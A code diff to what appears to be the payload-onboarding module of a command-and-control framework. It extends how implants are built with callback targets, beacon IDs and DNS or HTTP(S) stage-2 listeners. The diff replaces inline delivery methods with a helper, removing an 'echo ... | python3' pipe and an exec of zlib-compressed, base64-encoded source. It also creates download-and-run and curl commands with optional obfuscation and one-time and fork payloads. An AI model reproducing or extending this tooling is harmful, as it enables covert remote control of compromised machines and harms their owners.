@@ -20,6 +20,8 @@ from .onboarding_bootstrap import BOOTSTRAP_SOURCE
 from .onboarding_store import OnboardingStore
 from .onboarding_transports import get_onboarding_transport_source
 from .payload_builder import _DH_GENERATOR, _DH_PRIME, PayloadBuilder
+from .payload_target import PayloadTargetError, format_target, parse_callback_target, validate_public_url
+from .payload_templates import PayloadTemplateError, PayloadTemplateManager
 from .tls_manager import cert_fingerprint
 
 
@@ -366,8 +368,14 @@ class OnboardingManager:
         kind = "registration" if mode == "registration" else "one_time" if mode == "one_time" else "fork"
         protocol = str(deployment.get("stage2_protocol") or "tcp").lower()
         connect_host = str(deployment.get("connect_host") or "")
-        host = connect_host or str(deployment.get("stage2_host") or "127.0.0.1")
-        port = int(deployment.get("stage2_port") or 0)
+        host = str(deployment.get("stage2_host") or connect_host or "127.0.0.1")
+        port = int(deployment.get("stage2_port") or deployment.get("connect_port") or 0)
+        connect_path = str(deployment.get("connect_path") or "")
+        template_id = str(deployment.get("python_template_id") or "")
+        templates = getattr(self.runtime, "payload_templates", None) or PayloadTemplateManager(self.runtime)
+        template = templates.resolve(template_id or templates.default_id())
+        profile = str(template.get("profile") or "py3_modern")
+        callback_target = format_target(host, port) if host and port else ""
         deployment_token = secrets.token_urlsafe(32)
         one_time_token = secrets.token_urlsafe(32) if mode in {"one_time", "fork"} else ""
         one_time_id = new_id("fork_") if mode == "fork" else new_id("onetime_") if mode == "one_time" else ""
@@ -390,7 +398,13 @@ class OnboardingManager:
             "dns_domain": dns_domain,
             "dns_resolver": str(deployment.get("dns_resolver") or options.get("dns_resolver") or ""),
             "dns_resolver_port": int(deployment.get("dns_resolver_port") or options.get("dns_resolver_port") or 53),
+            "python_template_id": str(template.get("id") or ""),
+            "python_profile": profile,
+            "python_template_name": str(template.get("name") or ""),
+            "callback_target": callback_target,
         }
+        if connect_path:
+            config["http_path"] = connect_path
         if mode in {"one_time", "fork"}:
             config["one_time_id"] = one_time_id
             config["one_time_token"] = one_time_token
@@ -409,18 +423,14 @@ class OnboardingManager:
                     config["tls_pin_sha256"] = cert_fingerprint(cert_path)
                 except Exception:
                     pass
-        source = self._bootstrap_source(config)
+        source = self._bootstrap_source(config, template_id=str(template.get("id") or ""))
         launcher = self._launcher(source)
         launcher_hash = hashlib.sha256(launcher.encode("utf-8")).hexdigest()
         download_token = secrets.token_urlsafe(24)
         download_url = f"{self.runtime.data_plane.base_url}/p/{download_token}"
         builder = PayloadBuilder(self.runtime)
         ca_pem = builder._download_ca_pem(download_url)
-        methods = {
-            "direct_echo": "echo '" + launcher + "' | python3",
-            "short_downloader": builder._short_loader(download_url, obfuscated=False, ca_pem=ca_pem),
-            "curl": builder._curl_command(download_url, ca_pem=ca_pem),
-        }
+        methods = builder._base_methods(launcher, download_url, profile=profile, ca_pem=ca_pem)
         transient = {
             "id": deployment_id,
             "deployment_id": deployment_id,
@@ -437,6 +447,10 @@ class OnboardingManager:
             "expires_at": float(deployment.get("expires_at") or 0),
             "revoked": False,
             "settings": deployment.get("settings") or {},
+            "python_template_id": str(template.get("id") or ""),
+            "python_template_name": str(template.get("name") or ""),
+            "python_profile": profile,
+            "callback_target": callback_target,
             "methods": methods,
             "obfuscated_methods": {"direct_echo": False, "short_downloader": False, "curl": False},
             "obfuscated": False,
@@ -445,6 +459,8 @@ class OnboardingManager:
             "_obfuscated_launcher": "",
             "_direct_echo_launcher": "",
         }
+        if connect_path:
+            transient["http_path"] = connect_path
         def update(stored):
             item = (stored.get("deployments") or {}).get(deployment_id)
             if not item:
@@ -482,22 +498,24 @@ class OnboardingManager:
         self.runtime.store.event("payload.rotated", {"payload_id": deployment_id, "beacon_id": ""})
         return result
 
-    def _bootstrap_source(self, config: dict) -> str:
-        root = Path(__file__).resolve().parent
-        crypto_source = (root / "crypto.py").read_text(encoding="utf-8")
+    def _bootstrap_source(self, config: dict, template_id: str | None = None) -> str:
+        templates = getattr(self.runtime, "payload_templates", None) or PayloadTemplateManager(self.runtime)
+        try:
+            template = templates.resolve(template_id or config.get("python_template_id") or templates.default_id())
+        except PayloadTemplateError as exc:
+            raise OnboardingError(str(exc)) from exc
         config_key = new_config_key()
         config_blob = pack_config(config, config_key, b"cfg-onboard")
         config_init = packed_init(config_blob, split_key(config_key), b"cfg-onboard")
-        body = BOOTSTRAP_SOURCE.replace("CONFIG = __ONBOARD_CONFIG__", config_init)
-        body = body.replace("# __ONBOARD_TRANSPORT_CODE__", get_onboarding_transport_source(str(config.get("protocol", "tcp"))))
-        source = crypto_source + "\n\n" + RUNTIME_CONFIG_SOURCE + "\n\n" + body
+        try:
+            source = templates.compose_registration(template, str(config.get("protocol", "tcp")), config_init)
+        except PayloadTemplateError as exc:
+            raise OnboardingError(str(exc)) from exc
         return self.runtime.pipeline.prepare(source, "payload", filename="<registration-bootstrap>").source
 
     @staticmethod
     def _launcher(source: str) -> str:
-        import base64
-        import zlib
-        return 'import base64,zlib;exec(zlib.decompress(base64.b64decode("' + base64.b64encode(zlib.compress(source.encode("utf-8"), 9)).decode() + '")))'
+        return PayloadBuilder._normal_launcher(source)
 
     def _listener(self, listener_id: str) -> dict:
         listener = self.runtime.listeners.get(listener_id)
@@ -508,13 +526,37 @@ class OnboardingManager:
     def _create_download(self, *, kind: str, stage2_listener_id: str, name: str,
                          max_instances: int, settings: dict, mode: str = "registration",
                          ttl_seconds: int = 0, public_host: str = "",
+                         public_port: int | str | None = None,
+                         template_id: str | None = None,
+                         protocol_override: str | None = None,
                          public_base: str = "", require_data_plane: bool = True) -> dict:
         if require_data_plane:
             self.runtime.data_plane.ensure_ready()
         stage2 = self._listener(stage2_listener_id)
-        override_host = str(public_host or "").strip()
-        if override_host and not re.fullmatch(r"[A-Za-z0-9._:\[\]-]{1,253}", override_host):
-            raise OnboardingError("public_host must be an IP address or domain name")
+        templates = getattr(self.runtime, "payload_templates", None) or PayloadTemplateManager(self.runtime)
+        try:
+            template = templates.resolve(template_id or templates.default_id())
+        except PayloadTemplateError as exc:
+            raise OnboardingError(str(exc)) from exc
+        profile = str(template.get("profile") or "py3_modern")
+        base_protocol = str(stage2.get("protocol") or "tcp").lower()
+        base_port = int(stage2["port"])
+        try:
+            callback = parse_callback_target(
+                str(public_host or ""),
+                public_port,
+                default_protocol=str(protocol_override or base_protocol),
+                default_port=base_port,
+            )
+        except PayloadTargetError as exc:
+            raise OnboardingError(str(exc)) from exc
+        resolved_protocol = str(callback.get("protocol") or base_protocol).lower()
+        connect_host = str(callback.get("host") or "")
+        resolved_host = connect_host or str(stage2.get("public_host") or stage2.get("host") or "127.0.0.1")
+        resolved_port = int(callback.get("port") or base_port)
+        connect_path = str(callback.get("path") or "")
+        if connect_path and resolved_protocol not in {"http", "https"}:
+            raise OnboardingError("callback URL paths are only supported for http/https protocols")
         deployment_id = new_id("dep_")
         deployment_token = secrets.token_urlsafe(32)
         dh_private = secrets.randbelow(_DH_PRIME - 3) + 2
@@ -528,6 +570,13 @@ class OnboardingManager:
         expires_at = 0 if ttl_value <= 0 else time.time() + max(30, ttl_value)
         mode = "fork" if kind == "fork" else "one_time" if kind == "one_time" else "registration"
         stage2_options = stage2.get("options") or {}
+        dns_domain = str(
+            (connect_host if connect_host and resolved_protocol == "dns" and not re.fullmatch(r"[0-9.]+", connect_host) else "")
+            or stage2_options.get("dns_domain")
+            or stage2.get("dns_domain")
+            or ""
+        )
+        callback_target = format_target(resolved_host, resolved_port) if resolved_host and resolved_port else ""
         record = {
             "id": deployment_id,
             "deployment_id": deployment_id,
@@ -543,14 +592,20 @@ class OnboardingManager:
             "expires_at": expires_at,
             "revoked": False,
             "stage2_listener_id": stage2_listener_id,
-            "stage2_protocol": stage2.get("protocol"),
-            "stage2_host": override_host or stage2.get("public_host") or stage2.get("host") or "127.0.0.1",
-            "connect_host": override_host,
-            "stage2_port": int(stage2["port"]),
+            "stage2_protocol": resolved_protocol,
+            "stage2_host": resolved_host,
+            "connect_host": connect_host,
+            "connect_port": resolved_port,
+            "connect_path": connect_path,
+            "stage2_port": resolved_port,
             "stage2_options": dict(stage2_options),
-            "dns_domain": str((override_host if override_host and str(stage2.get("protocol")).lower() == "dns" and not re.fullmatch(r"[0-9.]+", override_host) else "") or stage2_options.get("dns_domain") or stage2.get("dns_domain") or ""),
+            "callback_target": callback_target,
+            "dns_domain": dns_domain,
             "dns_resolver": str(stage2_options.get("dns_resolver") or ""),
             "dns_resolver_port": int(stage2_options.get("dns_resolver_port") or 53),
+            "python_template_id": str(template.get("id") or ""),
+            "python_template_name": str(template.get("name") or ""),
+            "python_profile": profile,
             "dh_prime": str(_DH_PRIME),
             "dh_generator": _DH_GENERATOR,
             "dh_private": str(dh_private),
@@ -561,23 +616,29 @@ class OnboardingManager:
             "mode": mode,
             "key_id": one_time_id if mode in {"one_time", "fork"} else deployment_id,
             "beacon_id": one_time_id,
-            "protocol": stage2.get("protocol"),
-            "host": override_host or stage2.get("public_host") or stage2.get("host") or "127.0.0.1",
-            "port": int(stage2["port"]),
+            "protocol": resolved_protocol,
+            "host": resolved_host,
+            "port": resolved_port,
             "dh_prime": str(_DH_PRIME),
             "dh_generator": _DH_GENERATOR,
             "dh_server_pub": str(dh_server_pub),
-            "dns_domain": str((override_host if override_host and str(stage2.get("protocol")).lower() == "dns" and not re.fullmatch(r"[0-9.]+", override_host) else "") or stage2_options.get("dns_domain") or stage2.get("dns_domain") or ""),
+            "dns_domain": dns_domain,
             "dns_resolver": str(stage2_options.get("dns_resolver") or ""),
             "dns_resolver_port": int(stage2_options.get("dns_resolver_port") or 53),
+            "python_template_id": str(template.get("id") or ""),
+            "python_profile": profile,
+            "python_template_name": str(template.get("name") or ""),
+            "callback_target": callback_target,
         }
+        if connect_path:
+            config["http_path"] = connect_path
         if mode in {"one_time", "fork"}:
             config["one_time_id"] = one_time_id
             config["one_time_token"] = one_time_token
         else:
             config["deployment_id"] = deployment_id
             config["deployment_token"] = deployment_token
-        if str(stage2.get("protocol")).lower() == "https":
+        if resolved_protocol == "https":
             config_dir = self.runtime.settings.config_dir
             ca_path = config_dir / "ca.crt"
             cert_path = config_dir / "server.crt"
@@ -589,20 +650,22 @@ class OnboardingManager:
                     config["tls_pin_sha256"] = cert_fingerprint(cert_path)
                 except Exception:
                     pass
-        source = self._bootstrap_source(config)
+        source = self._bootstrap_source(config, template_id=str(template.get("id") or ""))
         launcher = self._launcher(source)
         launcher_hash = hashlib.sha256(launcher.encode("utf-8")).hexdigest()
         download_token = secrets.token_urlsafe(24)
         record["download_token"] = download_token
-        download_base = str(public_base or "").strip().rstrip("/") or self.runtime.data_plane.base_url.rstrip("/")
+        raw_public_base = str(public_base or "").strip().rstrip("/")
+        if raw_public_base:
+            try:
+                raw_public_base = validate_public_url(raw_public_base)
+            except PayloadTargetError as exc:
+                raise OnboardingError(str(exc)) from exc
+        download_base = raw_public_base or self.runtime.data_plane.base_url.rstrip("/")
         record["download_url"] = f"{download_base}/p/{download_token}"
         builder = PayloadBuilder(self.runtime)
         ca_pem = builder._download_ca_pem(record["download_url"])
-        methods = {
-            "direct_echo": "echo '" + launcher + "' | python3",
-            "short_downloader": builder._short_loader(record["download_url"], obfuscated=False, ca_pem=ca_pem),
-            "curl": builder._curl_command(record["download_url"], ca_pem=ca_pem),
-        }
+        methods = builder._base_methods(launcher, record["download_url"], profile=profile, ca_pem=ca_pem)
         obfuscated_methods = {"direct_echo": False, "short_downloader": False, "curl": False}
         # Keep the bootstrap as a transient active payload so the existing
         # payload.obfuscate action can regenerate any of the three methods.
@@ -612,9 +675,9 @@ class OnboardingManager:
             "name": name,
             "payload_type": kind,
             "listener_id": stage2_listener_id,
-            "protocol": stage2.get("protocol"),
-            "host": record["stage2_host"],
-            "port": record["stage2_port"],
+            "protocol": resolved_protocol,
+            "host": resolved_host,
+            "port": resolved_port,
             "download_url": record["download_url"],
             "size": len(launcher.encode("utf-8")),
             "launcher_hash": launcher_hash,
@@ -622,6 +685,10 @@ class OnboardingManager:
             "revoked": False,
             "deployment_id": deployment_id,
             "settings": settings,
+            "python_template_id": str(template.get("id") or ""),
+            "python_template_name": str(template.get("name") or ""),
+            "python_profile": profile,
+            "callback_target": callback_target,
             "methods": dict(methods),
             "obfuscated_methods": dict(obfuscated_methods),
             "obfuscated": False,
@@ -630,6 +697,8 @@ class OnboardingManager:
             "_obfuscated_launcher": "",
             "_direct_echo_launcher": "",
         }
+        if connect_path:
+            transient["http_path"] = connect_path
         self.runtime.active_payloads[download_token] = transient
         self._write_download(download_token, launcher, kind, methods=methods, expires_at=expires_at)
         self.store.update(lambda data: data.setdefault("deployments", {}).__setitem__(deployment_id, record))
@@ -640,9 +709,13 @@ class OnboardingManager:
             "name": name,
             "deployment_id": deployment_id,
             "beacon_id": one_time_id if kind == "one_time" else "",
-            "protocol": stage2.get("protocol"),
-            "host": record["stage2_host"],
-            "port": record["stage2_port"],
+            "protocol": resolved_protocol,
+            "host": resolved_host,
+            "port": resolved_port,
+            "callback_target": callback_target,
+            "python_template_id": str(template.get("id") or ""),
+            "python_template_name": str(template.get("name") or ""),
+            "python_profile": profile,
             "size": len(launcher.encode("utf-8")),
             "launcher_hash": launcher_hash,
             "download_url": record["download_url"],
@@ -674,6 +747,9 @@ class OnboardingManager:
             settings=settings,
             ttl_seconds=int(args.get("ttl_seconds", 0) or 0),
             public_host=str(args.get("public_host") or args.get("host") or ""),
+            public_port=args.get("public_port") or args.get("connect_port"),
+            template_id=str(args.get("template_id") or args.get("python_template_id") or ""),
+            public_base=str(args.get("public_url") or ""),
         )
 
     def generate_one_time_payload(self, args: dict) -> dict:
@@ -691,6 +767,8 @@ class OnboardingManager:
             name=str(args.get("name", "一次性载荷")),
             public_url=args.get("public_url"),
             public_host_override=str(args.get("public_host") or args.get("host") or ""),
+            public_port_override=args.get("public_port") or args.get("connect_port"),
+            template_id=str(args.get("template_id") or args.get("python_template_id") or ""),
             fast_interval=settings["fast_interval"],
             slow_interval=settings["slow_interval"],
             finish_delay=settings["finish_delay"],
@@ -745,7 +823,11 @@ class OnboardingManager:
             fallback_after_seconds=float(settings.get("fallback_after_seconds", 300)),
             beacon_id=str(registration.get("beacon_id", "")),
             token=str(registration.get("instance_token", "")),
-            public_host_override=str(deployment.get("connect_host") or ""),
+            public_host_override=str(deployment.get("stage2_host") or deployment.get("connect_host") or ""),
+            public_port_override=deployment.get("stage2_port") or deployment.get("connect_port") or None,
+            protocol_override=str(deployment.get("stage2_protocol") or ""),
+            callback_path=str(deployment.get("connect_path") or ""),
+            template_id=str(deployment.get("python_template_id") or ""),
         )
         record = self.runtime.active_payloads.get(payload["token"], {})
         record["_onboarding_instance"] = True
@@ -819,6 +901,10 @@ class OnboardingManager:
             "status": "pending_verify",
             "probes": probe["probes"],
             "online_attempted": False,
+            "python_template_id": str(deployment.get("python_template_id") or ""),
+            "python_template_name": str(deployment.get("python_template_name") or ""),
+            "python_profile": str(deployment.get("python_profile") or "py3_modern"),
+            "callback_target": str(deployment.get("callback_target") or ""),
         }
         def reserve_registration(stored):
             dep = stored.setdefault("deployments", {}).get(deployment_id)
@@ -1063,6 +1149,10 @@ class OnboardingManager:
                 "max_concurrent_tasks": int(settings.get("max_concurrent_tasks", 8)),
                 "fallback_after_seconds": float(settings.get("fallback_after_seconds", 300)),
             },
+            public_host=str(parent_payload.get("host") or ""),
+            public_port=parent_payload.get("port") or None,
+            template_id=str(parent_payload.get("python_template_id") or ""),
+            protocol_override=str(parent_payload.get("protocol") or ""),
             public_base=parent_base,
             require_data_plane=False,
         )
